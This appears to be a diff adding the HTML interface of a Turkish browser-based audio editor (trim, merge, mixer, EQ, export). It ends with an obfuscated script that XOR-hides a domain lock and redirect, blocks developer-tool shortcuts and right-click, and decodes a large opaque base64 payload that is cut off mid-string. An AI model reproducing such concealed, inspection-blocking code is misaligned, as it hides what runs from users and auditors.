+                            <input id="antiClickCheck" type="checkbox" checked style="accent-color:var(--cyan);">
+                            Kesim kenarlarında tıklama önleyici (3 ms mikro yumuşatma)
+                        </label>
+                    </div>
+
+                    <div class="card">
+                        <div class="card-title"><span>KIRPMA &amp; KESME İŞLEMLERİ</span></div>
+                        <div class="action-grid-2">
+                            <button id="panelTrimKeepBtn" class="btn btn-green" type="button" disabled title="IN–OUT arasını bırak, dışını sil">✂ Seçili Aralığı Tut (Trim)</button>
+                            <button id="panelCutMiddleBtn" class="btn btn-red" type="button" disabled title="IN–OUT arasını kesip çıkar (Delete)">🗑 Seçili Aralığı Çıkar</button>
+                            <button id="cutBeforePlayheadBtn" class="btn btn-amber" type="button" disabled title="Sarı imlecin solundaki her şeyi sil">⏮ İmleçten Öncesini Kes</button>
+                            <button id="cutAfterPlayheadBtn" class="btn btn-amber" type="button" disabled title="Sarı imlecin sağındaki her şeyi sil">⏭ İmleçten Sonrasını Kes</button>
+                        </div>
+                        <button id="directExportSelectionBtn" class="btn btn-cyan" type="button" disabled title="Sadece IN–OUT arasını direkt MP3/WAV indir">⬇ Sadece Seçili Aralığı Direkt İndir</button>
+                    </div>
+
+                    <div class="card">
+                        <div class="card-title"><span>OTOMATİK SESSİZLİK KIRPMA &amp; BÖLME</span></div>
+                        <div class="slider-row">
+                            <label><span>Sessizlik Eşiği (Threshold)</span><b id="silThreshVal">-42 dB</b></label>
+                            <input id="silThreshSlider" type="range" min="-60" max="-15" step="1" value="-42">
+                        </div>
+                        <div class="action-grid-2">
+                            <button id="autoTrimBtn" class="btn btn-cyan" type="button" disabled title="Baştaki ve sondaki sessizliği otomatik kırp">🪄 Baş/Son Oto-Kırp</button>
+                            <button id="stripAllSilenceBtn" class="btn" type="button" disabled title="Parça içindeki 0.5 sn'den uzun sessiz boşlukları temizle">🧹 Boşlukları Temizle</button>
+                        </div>
+                        <button id="splitDownloadBtn" class="btn" type="button" disabled title="Sarı imleç noktasından 2 parçaya bölüp ikisini de indir">🔪 İmleçten İkiye Böl &amp; İndir (2 Dosya)</button>
+                    </div>
+                </div>
+
+                
+                <div id="tab-merge" class="tab-pane grid-merge">
+                    <div class="card">
+                        <div class="card-title">
+                            <span>ARKA ARKAYA EKLE (BAŞA / İMLECE / SONA)</span>
+                            <span id="mergeSegCount" style="color:var(--amber);">0 parça</span>
+                        </div>
+                        <div class="slider-row">
+                            <label><span>Geçiş Yumuşatma (Crossfade)</span><b id="xfadeVal">0.00 sn</b></label>
+                            <input id="xfadeSlider" type="range" min="0" max="3" step="0.05" value="0">
+                        </div>
+                        <div class="action-grid-3">
+                            <button id="mergeStartBtn" class="btn btn-amber" type="button" disabled>⏮ Başa Ekle</button>
+                            <button id="mergeCursorBtn" class="btn" type="button" disabled>📍 İmlece Ekle</button>
+                            <button id="mergeEndBtn" class="btn btn-cyan" type="button" disabled>⏭ Sona Ekle</button>
+                        </div>
+                        <div id="mergeSegmentsBar" class="merge-seg-list" title="Birleştirilen parçaya tıklayıp IN–OUT aralığını o parçaya hizalayın"></div>
+                    </div>
+
+                    <div class="card">
+                        <div class="card-title">
+                            <span>BİRLEŞİK PARÇADA KES &amp; KIRP</span>
+                            <span id="mergeTrimBadge" style="color:var(--green);">—</span>
+                        </div>
+                        <div class="action-grid-3">
+                            <button id="mergeSetInBtn" class="btn btn-green" type="button" disabled title="Sarı imlecin olduğu yeri IN (Başlangıç) yap [I]">📍 IN [I]</button>
+                            <button id="mergeSetOutBtn" class="btn btn-red" type="button" disabled title="Sarı imlecin olduğu yeri OUT (Bitiş) yap [O]">📍 OUT [O]</button>
+                            <button id="mergePlaySelBtn" class="btn btn-cyan" type="button" disabled title="Sadece IN–OUT arasını dinle [P]">▶ Dinle</button>
+                        </div>
+                        <div class="action-grid-2">
+                            <button id="mergeTrimKeepBtn" class="btn btn-green" type="button" disabled title="IN–OUT arasını bırak, dışını kırp">✂ Aralığı Tut (Kırp)</button>
+                            <button id="mergeCutMidBtn" class="btn btn-red" type="button" disabled title="IN–OUT arasını kesip çıkar [Del]">🗑 Aralığı Kes/Çıkar</button>
+                            <button id="mergeCutBeforeBtn" class="btn btn-amber" type="button" disabled title="Sarı imlecin solunu sil">⏮ İmleç Öncesini Kes</button>
+                            <button id="mergeCutAfterBtn" class="btn btn-amber" type="button" disabled title="Sarı imlecin sağını sil">⏭ İmleç Sonrasını Kes</button>
+                        </div>
+                    </div>
+
+                    <div class="card" style="justify-content:space-between;">
+                        <div class="card-title"><span>HIZLI İŞLEMLER &amp; MİKSER</span></div>
+                        <div style="display:flex;flex-direction:column;gap:6px;">
+                            <button id="mergeDirectExportBtn" class="btn btn-cyan" type="button" disabled title="Sadece seçili IN–OUT aralığını direkt indir">⬇ Seçili Aralığı İndir</button>
+                            <button id="mergeSelectAllBtn" class="btn" type="button" disabled title="IN/OUT tutamaçlarını tüm parçaya sıfırla">▣ Tüm Aralığı Seç</button>
+                            <button id="gotoMixerTabBtn" class="btn btn-purple" type="button">🎚 Çoklu Mikser →</button>
+                        </div>
+                    </div>
+                </div>
+
+                
+                <div id="tab-mixer" class="tab-pane grid-mixer">
+                    <div class="card" style="gap:6px;">
+                        <div class="mixer-toolbar">
+                            <div style="display:flex;align-items:center;gap:6px;flex-wrap:wrap;">
+                                <button id="addMixLayerBtn" class="btn btn-purple" type="button" disabled>➕ Üst Üste Parça (Katman) Ekle</button>
+                                <button id="previewMixBtn" class="btn btn-cyan" type="button" disabled title="Tüm katmanları canlı ses ayarlarıyla birlikte dinle">▶ Miksi Canlı Dinle</button>
+                                <button id="auditionSelBtn" class="btn btn-cyan" type="button" disabled title="Seçili parçayı tek başına dinle (parça satırına veya dalgasına çift tıklamak da aynı)">🎧 Seçili Parçayı Dinle</button>
+                                <button id="selMasterBtn" class="btn" type="button" title="Spektrumda tüm miksi göster (↑/↓: parça seç, M: mute, S: solo)">📊 Master Spektrum</button>
+                                <button id="bakeMixBtn" class="btn btn-green" type="button" disabled title="Tüm aktif katmanları tek bir temiz parçada birleştir">✔ Tümünü Tek Parçaya Birleştir (Mixdown)</button>
+                            </div>
+                            <label style="display:flex;align-items:center;gap:6px;font-family:var(--mono);font-size:10.8px;color:var(--text-muted);cursor:pointer;">
+                                <input id="mixLimiterCheck" type="checkbox" checked style="accent-color:var(--green);">
+                                Yumuşak Limiter (Cızırtı / Clipping Önle)
+                            </label>
+                        </div>
+
+                        <div id="mixerTracksList" class="mixer-tracks-list">
+                            <div style="font-family:var(--mono);font-size:11px;color:var(--text-muted);padding:14px;text-align:center;">
+                                Önce bir ana ses dosyası açın, ardından <b>➕ Üst Üste Parça Ekle</b> ile 2., 3. veya daha fazla katman ekleyip her birinin sesini ayrı ayrı ayarlayın.
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                
+                <div id="tab-dsp" class="tab-pane grid-dsp">
+                    <div class="card">
+                        <div class="card-title"><span>SES &amp; HIZ / PERDE</span></div>
+                        <div class="slider-row">
+                            <label><span>Kazanç (Gain)</span><b id="gainVal">0.0 dB</b></label>
+                            <input id="gainSlider" type="range" min="-24" max="24" step="0.5" value="0">
+                        </div>
+                        <div class="slider-row">
+                            <label><span>Oynatma Hızı</span><b id="speedVal">1.00x</b></label>
+                            <input id="speedSlider" type="range" min="0.5" max="2.0" step="0.02" value="1">
+                        </div>
+                        <div class="slider-row">
+                            <label><span>Stereo Pan (L/R)</span><b id="panVal">Merkez</b></label>
+                            <input id="panSlider" type="range" min="-1" max="1" step="0.05" value="0">
+                        </div>
+                    </div>
+
+                    <div class="card">
+                        <div class="card-title"><span>DİNAMİK KOMPRESÖR</span></div>
+                        <div class="slider-row">
+                            <label><span>Eşik (Threshold)</span><b id="compThreshVal">-18 dB</b></label>
+                            <input id="compThreshSlider" type="range" min="-50" max="0" step="1" value="-18">
+                        </div>
+                        <div class="slider-row">
+                            <label><span>Oran (Ratio)</span><b id="compRatioVal">1.0:1 (Kapalı)</b></label>
+                            <input id="compRatioSlider" type="range" min="1" max="16" step="0.5" value="1">
+                        </div>
+                        <div class="slider-row">
+                            <label><span>Dip Ses Filtresi (HPF)</span><b id="hpfVal">Kapalı</b></label>
+                            <input id="hpfSlider" type="range" min="0" max="400" step="10" value="0">
+                        </div>
+                    </div>
+
+                    <div class="card">
+                        <div class="card-title"><span>REVERB &amp; ECHO (DELAY)</span></div>
+                        <div class="slider-row">
+                            <label><span>Salon Yankısı (Reverb)</span><b id="reverbVal">%0</b></label>
+                            <input id="reverbSlider" type="range" min="0" max="0.85" step="0.05" value="0">
+                        </div>
+                        <div class="slider-row">
+                            <label><span>Echo / Delay Miktarı</span><b id="delayMixVal">%0</b></label>
+                            <input id="delayMixSlider" type="range" min="0" max="0.75" step="0.05" value="0">
+                        </div>
+                        <div class="slider-row">
+                            <label><span>Delay Süresi</span><b id="delayTimeVal">250 ms</b></label>
+                            <input id="delayTimeSlider" type="range" min="0.06" max="0.85" step="0.01" value="0.25">
+                        </div>
+                    </div>
+
+                    <div class="card" style="justify-content:space-between;">
+                        <div class="card-title"><span>KALICI İŞLE (DSP + EQ)</span></div>
+                        <div style="font-size:11px;color:var(--text-muted);line-height:1.45;">
+                            Tüm DSP ve EQ ayarları canlı önizlenir. Dalga formuna kalıcı işlemek için <b>İşle</b>'ye basın (aralık daraltıldıysa sadece IN–OUT arasına işlenir).
+                        </div>
+                        <div style="display:flex;gap:6px;margin-top:4px;">
+                            <button id="applyFxBtn" class="btn btn-green" type="button" style="flex:1;" disabled>✔ DSP + EQ İşle</button>
+                            <button id="resetFxBtn" class="btn" type="button">↺ Sıfırla</button>
+                        </div>
+                    </div>
+                </div>
+
+                
+                <div id="tab-eq" class="tab-pane grid-eq">
+                    <div class="card" style="justify-content:space-between;">
+                        <div class="card-title"><span>EQ PRESETLERİ</span></div>
+                        <select id="eqPresetSelect">
+                            <option value="flat">Flat (Düz)</option>
+                            <option value="bass">Bass Boost (Güçlü Bas)</option>
+                            <option value="vocal">Vocal Clear (Net Ses/Podcast)</option>
+                            <option value="treble">Treble Crisp (Parlak Tiz)</option>
+                            <option value="radio">Telsiz / Radyo Efekti</option>
+                            <option value="cinema">Sinematik Dolgun</option>
+                        </select>
+                        <div style="display:flex;gap:6px;">
+                            <button id="applyEqBtn" class="btn btn-green" type="button" style="flex:1;" disabled>✔ DSP + EQ İşle</button>
+                            <button id="resetEqBtn" class="btn" type="button">↺ Flat</button>
+                        </div>
+                    </div>
+
+                    <div class="eq-bands">
+                        <div class="eq-band">
+                            <div class="freq">60 Hz</div>
+                            <div class="db" id="eqVal0">0 dB</div>
+                            <input class="eq-slider" data-band="0" type="range" min="-15" max="15" step="0.5" value="0">
+                            <div style="color:var(--text-muted);font-size:9.5px;">Sub Bass</div>
+                        </div>
+                        <div class="eq-band">
+                            <div class="freq">250 Hz</div>
+                            <div class="db" id="eqVal1">0 dB</div>
+                            <input class="eq-slider" data-band="1" type="range" min="-15" max="15" step="0.5" value="0">
+                            <div style="color:var(--text-muted);font-size:9.5px;">Warmth</div>
+                        </div>
+                        <div class="eq-band">
+                            <div class="freq">1 kHz</div>
+                            <div class="db" id="eqVal2">0 dB</div>
+                            <input class="eq-slider" data-band="2" type="range" min="-15" max="15" step="0.5" value="0">
+                            <div style="color:var(--text-muted);font-size:9.5px;">Mid / Vokal</div>
+                        </div>
+                        <div class="eq-band">
+                            <div class="freq">4 kHz</div>
+                            <div class="db" id="eqVal3">0 dB</div>
+                            <input class="eq-slider" data-band="3" type="range" min="-15" max="15" step="0.5" value="0">
+                            <div style="color:var(--text-muted);font-size:9.5px;">Presence</div>
+                        </div>
+                        <div class="eq-band">
+                            <div class="freq">12 kHz</div>
+                            <div class="db" id="eqVal4">0 dB</div>
+                            <input class="eq-slider" data-band="4" type="range" min="-15" max="15" step="0.5" value="0">
+                            <div style="color:var(--text-muted);font-size:9.5px;">Air / Tiz</div>
+                        </div>
+                    </div>
+                </div>
+
+                
+                <div id="tab-export" class="tab-pane grid-export">
+                    <div class="card">
+                        <div class="card-title"><span>FORMAT &amp; KALİTE</span></div>
+                        <div class="slider-row">
+                            <label><span>Çıktı Formatı</span></label>
+                            <select id="exportFormatSelect">
+                                <option value="mp3">MP3 (Sıkıştırılmış — lamejs)</option>
+                                <option value="wav">WAV (16-bit PCM Kayıpsız)</option>
+                            </select>
+                        </div>
+                        <div class="slider-row" id="bitDepthGroup" style="display:none;">
+                            <label><span>WAV Bit Derinliği</span></label>
+                            <select id="exportBitDepthSelect">
+                                <option value="16">16-bit (TPDF dither ile)</option>
+                                <option value="24" selected>24-bit (Stüdyo)</option>
+                            </select>
+                        </div>
+                        <div class="slider-row" id="bitrateGroup">
+                            <label><span>MP3 Bitrate</span></label>
+                            <select id="exportBitrateSelect">
+                                <option value="128">128 kbps (Standart)</option>
+                                <option value="192" selected>192 kbps (Yüksek)</option>
+                                <option value="256">256 kbps (Çok Yüksek)</option>
+                                <option value="320">320 kbps (Stüdyo Maksimum)</option>
+                            </select>
+                        </div>
+                    </div>
+
+                    <div class="card">
+                        <div class="card-title"><span>KAPSAM &amp; EFEKT DAHİL ETME</span></div>
+                        <div class="slider-row">
+                            <label><span>Dışa Aktarılacak Aralık</span></label>
+                            <select id="exportScopeSelect">
+                                <option value="all">Tüm Parça</option>
+                                <option value="selection">Sadece IN–OUT Aralığı</option>
+                            </select>
+                        </div>
+                        <label style="display:flex;align-items:center;gap:7px;font-size:11.2px;color:var(--text);cursor:pointer;">
+                            <input id="exportIncludeMixCheck" type="checkbox" checked style="accent-color:var(--purple,#b388ff);">
+                            <span id="exportMixLabel">Mikser katmanlarını dahil et (katman yok)</span>
+                        </label>
+                        <div class="slider-row">
+                            <label><span>Normalizasyon (Tepe)</span></label>
+                            <select id="exportNormSelect">
+                                <option value="0">Kapalı</option>
+                                <option value="-0.3">-0.3 dBFS (Mastering)</option>
+                                <option value="-1" selected>-1 dBFS (Streaming güvenli)</option>
+                                <option value="-3">-3 dBFS</option>
+                            </select>
+                        </div>
+                        <div style="display:grid;grid-template-columns:1fr 1fr;gap:6px;">
+                            <div class="slider-row"><label><span>Fade-in (sn)</span></label><input id="exportFadeInInput" type="number" min="0" max="30" step="0.05" value="0"></div>
+                            <div class="slider-row"><label><span>Fade-out (sn)</span></label><input id="exportFadeOutInput" type="number" min="0" max="30" step="0.05" value="0"></div>
+                        </div>
+                        <label style="display:flex;align-items:center;gap:7px;font-size:11.2px;color:var(--text);margin-top:4px;cursor:pointer;">
+                            <input id="exportWithFxCheck" type="checkbox" checked style="accent-color:var(--cyan);">
+                            Canlı DSP &amp; EQ ayarlarını çıktıya dahil et
+                        </label>
+                    </div>
+
+                    <div class="card" style="justify-content:space-between;">
+                        <div class="card-title"><span>DOSYA ADI &amp; İNDİR</span></div>
+                        <input id="exportFilenameInput" type="text" value="secovvv_mix">
+                        <div id="exportReport" class="export-report">Rapor: dışa aktarımdan sonra süre, boyut, tepe ve RMS seviyeleri burada görünür.</div>
+                        <button id="doExportBtn" class="btn btn-green" type="button" style="padding:8px;" disabled>⬇ İŞLE VE İNDİR</button>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        
+        <footer class="statusbar">
+            <div class="status-left">
+                <span><span class="status-dot"></span><span id="statusText">Hazır — Bir ses dosyası yükleyin</span></span>
+                <span id="fileNameLabel">DOSYA: —</span>
+            </div>
+            <div>Kısayollar: <b>Space</b> Oynat | <b>I / O</b> IN-OUT | <b>P</b> Aralık | <b>Del</b> Sil | <b>Ctrl+Z/Y</b></div>
+        </footer>
+    </div>
+
+    
+<script>
+(function(){
+  var _d=function(a){return String.fromCharCode.apply(null,a.map(function(c){return c^73}))};
+  var _h=_d([58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38]);
+  var _r=_d([33, 61, 61, 57, 58, 115, 102, 102, 58, 44, 42, 38, 63, 63, 63, 103, 46, 32, 61, 33, 60, 43, 103, 32, 38, 102, 58, 38, 60, 39, 45, 44, 45, 32, 61, 38, 59, 103, 33, 61, 36, 37]);
+  var _kill=function(){
+    try{document.documentElement.innerHTML="";}catch(_e){}
+    try{if(window.top!==window.self)window.top.location.replace(_r);}catch(_e){}
+    try{window.location.replace(_r);}catch(_e){window.location.href=_r;}
+  };
+  var _inFrame=false;
+  try{_inFrame=(window.top!==window.self);}catch(_e){_inFrame=true;}
+  if(_inFrame){_kill();return;}
+  var _c=(window.location&&window.location.hostname?window.location.hostname:"").toLowerCase();
+  var _pr=(window.location&&window.location.protocol?window.location.protocol:"").toLowerCase();
+  if(_c!==_h||(_pr!=="https:"&&_pr!=="http:")){_kill();return;}
+  document.addEventListener("contextmenu",function(e){
+    if(e.target&&/^(INPUT|TEXTAREA)$/.test(e.target.tagName))return;
+    e.preventDefault();
+  },true);
+  document.addEventListener("keydown",function(e){
+    var k=(e.key||"").toUpperCase();
+    var cs=e.ctrlKey&&e.shiftKey;
+    if(k==="F12"||(cs&&(k==="I"||k==="J"||k==="C"||k==="K"))||(e.ctrlKey&&!e.altKey&&(k==="U"||k==="S"))){
+      e.preventDefault();e.stopPropagation();return false;
+    }
+  },true);
+  try{
+    console.clear();
+    console.log("%cDUR! %cSECOVVV TELIF HAKKI KORUMASI","color:#ff2a4b;font-size:28px;font-weight:900;","color:#00f0ff;font-size:18px;font-weight:800;");
+    console.log("%cBu sayfanin kaynak kodlari sifrelenmis ve "+_h+" alan adina kilitlenmistir. Izinsiz kopyalanmasi yasaktir.","color:#cbd5e1;font-size:13px;");
+  }catch(_e){}
+  if(false){
+    setInterval(function(){
+      var _t0=performance.now();
+      (function(){return false;}["constructor"]("debugger")());
+      if(performance.now()-_t0>120){_kill();}
+    },2500);
+  }
+  var _p=atob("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